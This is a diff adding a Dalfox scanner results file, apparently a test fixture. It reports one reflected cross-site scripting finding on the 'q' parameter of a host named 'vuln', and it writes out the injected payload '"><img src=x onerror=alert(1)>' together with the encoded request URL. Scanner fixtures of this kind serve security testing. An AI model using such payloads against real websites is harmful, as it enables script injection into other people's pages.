@@ -1,0 +1,24 @@
+{
+  "meta": {
+    "dalfox_version": "3.3.0",
+    "incomplete": false,
+    "failed_requests": 0
+  },
+  "findings": [
+    {
+      "type": "V",
+      "type_description": "Vulnerable",
+      "inject_type": "inHTML-URL",
+      "method": "GET",
+      "data": "http://vuln:8080/search?q=%22%3E%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E",
+      "param": "q",
+      "payload": "\"><img src=x onerror=alert(1)>",
+      "evidence": "1 line: <img src=x onerror=alert(1)>",
+      "cwe": "CWE-79",
+      "severity": "High",
+      "message_id": 1,
+      "message_str": "Triggered XSS Payload",
+      "detection_method": "dom"
+    }
+  ]
+}
